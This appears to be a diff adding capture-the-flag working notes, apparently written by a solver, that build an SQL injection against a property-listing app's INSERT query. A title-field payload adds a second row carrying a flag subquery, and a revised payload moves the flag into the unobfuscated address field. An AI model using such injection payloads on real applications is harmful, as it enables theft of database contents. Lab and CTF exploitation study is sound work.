@@ -1,0 +1,38 @@
+Testing SQL injection syntax:
+
+Original query from add_property():
+INSERT INTO properties (description, address, price, property_type, bedrooms, bathrooms, area_sqft, amenities, contact_info,title)
+VALUES ('$description', '$address', $price, '$property_type', $bedrooms, $bathrooms, $area_sqft, '$amenities', '$contact_info','$title')
+
+If we inject in title:  t1'),((SELECT flag FROM flag),'addr',1234,'apartment',1,1,500,'amen','cont','t2')--
+
+The resulting SQL would be:
+INSERT INTO properties (description, address, price, property_type, bedrooms, bathrooms, area_sqft, amenities, contact_info,title)
+VALUES ('d1', 'a1', 1000, 'apartment', 1, 1, 500, 'a1', 'c1','t1'),
+       ((SELECT flag FROM flag),'addr',1234,'apartment',1,1,500,'amen','cont','t2')-- ')
+
+Column mapping for second row:
+1. description = (SELECT flag FROM flag)
+2. address = 'addr'
+3. price = 1234
+4. property_type = 'apartment'
+5. bedrooms = 1
+6. bathrooms = 1
+7. area_sqft = 500
+8. amenities = 'amen'
+9. contact_info = 'cont'
+10. title = 't2'
+
+This looks syntactically correct! The subquery should execute and insert the flag value as the description of a new property.
+
+Then on delete-property.php, we should be able to see the property title ('t2') without obfuscation.
+But the description with the flag would still be shown on property details page even for non-admins? No, it's obfuscated there too.
+
+Hmm, but delete-property.php only shows title and address unobfuscated, not description!
+
+Let me revise - I should put the flag in the ADDRESS field instead!
+
+New injection:
+t1'),('desc',(SELECT flag FROM flag),1234,'apartment',1,1,500,'amen','cont','t2')--
+
+This puts the flag in the address field!
